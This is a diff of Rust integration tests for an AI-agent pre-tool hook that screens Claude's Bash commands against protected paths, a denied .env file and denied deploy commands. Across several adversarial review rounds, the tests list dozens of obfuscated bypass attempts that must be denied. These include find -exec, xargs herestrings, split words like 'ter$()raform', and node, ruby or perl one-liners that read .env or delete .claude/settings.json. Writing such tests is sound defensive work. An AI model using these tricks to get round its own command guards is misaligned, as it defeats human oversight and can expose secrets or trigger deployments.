+        "\n[security]\nprotected-paths = [\"infra/prod/**\"]\ndeny-read-paths = [\".env\"]\ndeny-commands = [[\"pulumi\", \"up\"]]\n",
+    );
+    fs::write(&cfg_path, cfg).unwrap();
+    fs::create_dir_all(project.path().join(".base/canon/verifiers")).unwrap();
+    fs::write(
+        project.path().join(".base/canon/verifiers/ci.md"),
+        "---\nid: ci\ndescription: Smoke check\nchecks:\n  - id: ok\n    run: [cargo, --version]\n    timeout-seconds: 30\n---\n\nSmoke check.\n",
+    )
+    .unwrap();
+    success(project.path(), home.path(), &["sync"]);
+
+    // HIGH-1: standalone unsigned verifier receipt (no approval) must fail `log --verify --require-signed`
+    let key_dir = TempDir::new().unwrap();
+    let key_file = key_dir.path().join("hmac.key");
+    fs::write(&key_file, "round6-secret-signing-key-32bytes!!\n").unwrap();
+    fs::create_dir_all(project.path().join(".base/runs/r1")).unwrap();
+    success(
+        project.path(),
+        home.path(),
+        &["verify", "ci", "--run", "r1"],
+    );
+    let unsigned_fail = base(
+        project.path(),
+        home.path(),
+        &[
+            "log",
+            "--verify",
+            "--require-signed",
+            "--key-file",
+            &key_file.display().to_string(),
+        ],
+    );
+    assert!(
+        !unsigned_fail.status.success(),
+        "unsigned standalone verifier receipt must fail --require-signed"
+    );
+    let unsigned_stderr = String::from_utf8_lossy(&unsigned_fail.stderr);
+    let unsigned_stdout = String::from_utf8_lossy(&unsigned_fail.stdout);
+    assert!(
+        unsigned_stderr.contains("unsigned") || unsigned_stdout.contains("unsigned"),
+        "expected unsigned signature diagnostic, got stdout={unsigned_stdout} stderr={unsigned_stderr}"
+    );
+
+    let check_claude_bash = |cmd: &str, expect_deny: bool| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        if expect_deny {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            assert!(
+                !stdout.trim().is_empty(),
+                "expected hook denial for command `{cmd}`, got empty stdout (rc={:?}, stderr={})",
+                out.status.code(),
+                String::from_utf8_lossy(&out.stderr)
+            );
+            assert_hook_denied(&out, "claude");
+        } else {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            assert!(out.status.success(), "expected allow for `{cmd}`: {stdout}");
+            assert!(
+                !stdout.contains("deny"),
+                "unexpected deny for `{cmd}`: {stdout}"
+            );
+        }
+    };
+
+    for cmd in [
+        // HIGH-2: find -exec/-execdir/-ok/-okdir command inspection
+        "find . -maxdepth 0 -exec pulumi up \\;",
+        "find . -maxdepth 0 -exec git push origin main \\;",
+        "find . -maxdepth 0 -exec sh -c \"pulumi up\" \\;",
+        "find . -maxdepth 0 -ok base approve r1 plan-approval \\;",
+        // HIGH-3: xargs groups, stdin redirects, echo -e newlines, sh -c --, python3 -c
+        "{ echo \"origin main\"; } | xargs git push",
+        "(echo \"origin main\") | xargs git push",
+        "xargs git <<< \"push origin main\"",
+        "xargs git push <<< \"origin main\"",
+        "xargs mv <<< \"infra/prod/app.tf /tmp/x\"",
+        "xargs pulumi <<< \"up\"",
+        "xargs cat <<< \".env\"",
+        "echo -e \"origin\\nmain\" | xargs git push",
+        "echo \"import os; os.system('pulumi up')\" | xargs python3 -c",
+        "echo \"pulumi up\" | xargs sh -c --",
+        // HIGH-4: interpreter flags & perl/ruby -pi.bak
+        "node -p -e \"require('fs').readFileSync('.env')\"",
+        "node --print -e \"require('fs').readFileSync('.env')\"",
+        "node --title foo -e \"require('child_process').execSync('git push origin main')\"",
+        "python3 -Pc \"open('.env').read()\"",
+        "python3 -uW once -c \"import subprocess; subprocess.run(['pulumi','up'])\"",
+        "python3 --check-hash-based-pycs always -c \"import subprocess; subprocess.run(['pulumi','up'])\"",
+        "ruby -rfileutils -e \"File.read('.env')\"",
+        "ruby -Eutf-8 -e \"File.read('.env')\"",
+        "ruby -pi.bak -e \"gsub(/a/,'b')\" infra/prod/app.tf",
+        "perl -Iext -ne \"system('pulumi up')\"",
+        "perl -MEnglish -e \"system('pulumi up')\"",
+        "perl -e \"1\" -e \"system('pulumi up')\"",
+        "perl -pi.bak -e \"s/a/b/\" infra/prod/app.tf",
+        // HIGH-5: nested $(...) double quotes + nested escaped backticks + split_raw quote stripping
+        "echo $(echo \"$(echo \"a)b\")\" && pu'l'umi up)",
+        "cat <<< `echo \\`git push origin main\\``",
+        // MEDIUM-1: timeout infinity/+10 and chrt priority positional args
+        "timeout infinity pulumi up",
+        "timeout +10 pulumi up",
+        "chrt 10 pulumi up",
+    ] {
+        check_claude_bash(cmd, true);
+    }
+
+    // LOW-1 negative check: unrelated `$var` + word containing `approve` substring must not false-positive
+    check_claude_bash("echo $msg approves", false);
+}
+
+#[test]
+fn v1_0_1_adversarial_round7_all_findings_fixed() {
+    let project = TempDir::new().unwrap();
+    let home = TempDir::new().unwrap();
+    setup_git_repo(project.path(), "main");
+    success(project.path(), home.path(), &["init", "--project"]);
+
+    let cfg_path = project.path().join(".base/base.toml");
+    let mut cfg = fs::read_to_string(&cfg_path).unwrap();
+    cfg.push_str(
+        "\n[security]\nprotected-paths = [\"infra/prod/**\"]\ndeny-read-paths = [\".env\"]\ndeny-commands = [[\"terraform\", \"apply\"], [\"pulumi\", \"up\"]]\n",
+    );
+    fs::write(&cfg_path, cfg).unwrap();
+    success(project.path(), home.path(), &["sync"]);
+
+    let check_claude_bash = |cmd: &str| {
+        let payload = serde_json::json!({
+            "tool_name": "Bash",
+            "tool_input": { "command": cmd },
+            "cwd": project.path().to_string_lossy()
+        })
+        .to_string();
+        let out = run_hook_raw(
+            project.path(),
+            home.path(),
+            &[
+                "__hook",
+                "pre-tool",
+                "--target",
+                "claude",
+                "--default-branch",
+                "main",
+            ],
+            payload.as_bytes(),
+        );
+        let stdout = String::from_utf8_lossy(&out.stdout);
+        assert!(
+            !stdout.trim().is_empty(),
+            "expected hook denial for command `{cmd}`, got empty stdout (rc={:?}, stderr={})",
+            out.status.code(),
+            String::from_utf8_lossy(&out.stderr)
+        );
+        assert_hook_denied(&out, "claude");
+    };
+
+    for cmd in [
+        // HIGH-1: pipe into subshell/brace-grouped xargs
+        "echo \"push origin main\" | (xargs git)",
+        "echo \"terraform apply\" | { xargs sh -c; }",
+        "echo \"infra/prod/main.tf\" | (xargs rm)",
+        // HIGH-2: heredoc & fd-prefixed herestring into xargs
+        "xargs git <<EOF\npush origin main\nEOF",
+        "xargs terraform <<EOF\napply\nEOF",
+        "xargs git 0<<<\"push origin main\"",
+        // HIGH-3: inline $() joining inside words
+        "base appr$()ove r1 plan-approval",
+        "ter$()raform apply",
+        "git p$()ush origin main",
+        "cat .e$()nv",
+        // HIGH-4: recursive find -exec -> sh -c -> find -exec
+        "find . -exec sh -c \"find / -exec terraform apply \\;\" \\;",
+        // HIGH-5: Err(()) depth fallback with single-quoted push
+        "echo $(echo $(echo $(echo $(echo $(git p'u'sh origin main)))))",
+        // MEDIUM-1: leading-dot fractional timeout duration
+        "timeout .5 terraform apply",
+        // MEDIUM-2: Ruby File.delete and Node fs.rm mutation calls
+        "ruby -e 'File.delete(\"infra/prod/main.tf\")'",
+        "node -e 'require(\"fs\").rm(\"infra/prod/main.tf\", ()=>{})'",
+        // Round 8 MEDIUM-1: quote/backslash mutators in Err(()) fallback
+        "echo $(echo $(echo $(echo $(echo $(r'm' .claude/settings.json)))))",
+        "r'm' .claude/settings.json \"oops",
+        // Round 8 MEDIUM-2: inline $() collapse at depth >= 4
+        "echo $(echo $(echo $(echo $(echo $(cat .e$()nv)))))",
+        "echo $(echo $(echo $(echo $(echo $(base appr$()ove r1 plan-approval)))))",
+        "echo $(echo $(echo $(echo $(echo $(ter$()raform apply)))))",
+        "echo $(echo $(echo $(echo $(echo $(git p$()ush origin main)))))",
+        // Round 8 LOW-1: Node *Sync and child_process/system mutation helpers
+        "node -e 'require(\"fs\").unlinkSync(\".claude/settings.json\")'",
+        "node -e 'require(\"fs\").renameSync(\".claude/settings.json\", \"y\")'",
+        "node -e 'require(\"fs\").rmdirSync(\".claude/settings.json\")'",
+        "node -e 'require(\"child_process\").execSync(\"rm .claude/settings.json\")'",
+        "ruby -e 'system(\"rm .claude/settings.json\")'",
+        // Round 9 MEDIUM-1: non-empty silent inline $()/`` collapse at depth >= 4
+        "echo $(echo $(echo $(echo $(echo $(cat .e$(:)nv)))))",
+        "echo $(echo $(echo $(echo $(echo $(cat .e`:`nv)))))",
+        "echo $(echo $(echo $(echo $(echo $(r$(:)m .claude/settings.json)))))",
+        "echo $(echo $(echo $(echo $(echo $(rm .claude/sett$(:)ings.json)))))",
+        "echo $(echo $(echo $(echo $(echo $(base appr$(:)ove r1 plan-approval)))))",
+        "echo $(echo $(echo $(echo $(echo $(ter$(:)raform apply)))))",
+        "echo $(echo $(echo $(echo $(echo $(git p$(:)ush origin main)))))",
+        // Round 9 LOW-1: Node async/promises and child_process siblings
+        "node -e 'require(\"fs\").appendFile(\".claude/settings.json\", \"foo\", console.log)'",
+        "node -e 'require(\"fs\").copyFile(\"foo\", \".claude/settings.json\", console.log)'",
+        "node -e 'require(\"fs\").cp(\"foo\", \".claude/settings.json\", console.log)'",
+        "node -e 'require(\"child_process\").exec(\"rm .claude/settings.json\")'",
+        "node -e 'require(\"child_process\").spawn(\"rm\", [\".claude/settings.json\"])'",
+        "node -e 'require(\"child_process\").execFile(\"rm\", [\".claude/settings.json\"])'",
+    ] {
+        check_claude_bash(cmd);
+    }
 }
